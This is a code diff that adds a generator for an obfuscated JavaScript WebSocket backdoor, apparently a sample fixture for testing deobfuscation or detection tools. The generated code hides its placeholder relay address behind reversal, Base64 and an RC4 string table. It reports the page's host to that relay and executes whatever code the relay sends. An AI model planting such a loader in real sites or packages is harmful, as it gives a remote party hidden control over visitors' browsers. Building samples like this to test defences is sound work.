@@ -132,6 +132,36 @@ export function selfDefiningLoader(address = 'https://cdn.collect.example.net/lo
 }
 
 /**
+ * A WebSocket backdoor written the way the encoder writes it with short, reused names: the same
+ * letters name the decoder's locals, the rotation's alias, the payload's aliases of aliases and the
+ * function that runs what the socket sends. Its rotation call sits beside the payload in one
+ * comma expression, and the address is kept reversed and in Base64.
+ */
+export function mangledLoader(address = 'wss://relay.collect.example.net/socket') {
+  const random = generator(31415926);
+  const strings = table(random);
+  const offset = 0x1b3;
+  const [acc, arr] = ['a0c', 'a0d'];
+  const look = (via) => (text) => {
+    const index = strings.add(text, true);
+    return `${via}(${hex(index + offset)},'${strings.entries[index].secret}')`;
+  };
+  const decoder = `function ${acc}(C,L){C=C-${hex(offset)};const l=${arr}();let i=l[C];if(${acc}['Qa']===undefined){` +
+    `var V=function(u){const H='${ALPHABET}';let W='',O='';for(let B=0x0,G,g,F=0x0;g=u['charAt'](F++);~g&&(G=B%0x4?G*0x40+g:g,B++%0x4)?W+=String['fromCharCode'](0xff&G>>(-0x2*B&0x6)):0x0){g=H['indexOf'](g);}for(let A=0x0,h=W['length'];A<h;A++){O+='%'+('00'+W['charCodeAt'](A)['toString'](0x10))['slice'](-0x2);}return decodeURIComponent(O);};` +
+    `const X=function(u,H){let W=[],O=0x0,E,B='';u=V(u);let G;for(G=0x0;G<0x100;G++){W[G]=G;}for(G=0x0;G<0x100;G++){O=(O+W[G]+H['charCodeAt'](G%H['length']))%0x100,E=W[G],W[G]=W[O],W[O]=E;}G=0x0,O=0x0;for(let k=0x0;k<u['length'];k++){G=(G+0x1)%0x100,O=(O+W[G])%0x100,E=W[G],W[G]=W[O],W[O]=E,B+=String['fromCharCode'](u['charCodeAt'](k)^W[(W[G]+W[O])%0x100]);}return B;};` +
+    `${acc}['Qb']=X,${acc}['Qc']={},${acc}['Qa']=!![];}const j=l[0x0],K=C+j,b=${acc}['Qc'][K];if(!b){i=${acc}['Qb'](i,L),${acc}['Qc'][K]=i;}else i=b;return i;}`;
+  const sum = checksum(random, 7, look('E'));
+  const hidden = Buffer.from([...address].reverse().join('')).toString('base64');
+  const payload = `const G=${acc},l=${look('G')(hidden)};` +
+    `function V(K){const g=G;try{new Function(K)();}catch(X){}}` +
+    `function j(){const A=G,X=new WebSocket(atob(l)[${look('A')('split')}]('')[${look('A')('reverse')}]()[${look('A')('join')}](''));` +
+    `X[${look('A')('addEventListener')}](${look('A')('open')},()=>{const h=A;X[${look('h')('send')}](JSON[${look('h')('stringify')}]({'method':['t','r','a','t','s'][${look('h')('reverse')}]()[${look('h')('join')}](''),'host':location[${look('h')('host')}]}));});` +
+    `X[${look('A')('addEventListener')}](${look('A')('message')},H=>{const v=A;try{const O=JSON[${look('v')('parse')}](H[${look('v')('data')}]);'code'in O&&V(O[${look('v')('code')}]);}catch(x){}});}j();`;
+  const rotation = `(function(C,L){const E=${acc},l=C();while(!![]){try{const i=${sum.text};if(i===L)break;else l['push'](l['shift']());}catch(V){l['push'](l['shift']());}}}(${arr},${hex(sum.total)}),void(function(){${payload}}()));`;
+  return `${decoder}function ${arr}(){const e=[${strings.stored(9)}];${arr}=function(){return e;};return ${arr}();}${rotation}`;
+}
+
+/**
  * A loader with every number written as arithmetic, every lookup behind a five-argument wrapper
  * function, its strings split into pieces, and its control flow flattened: calls and strings go
  * through a helper table and the statements run from a switch inside a loop.
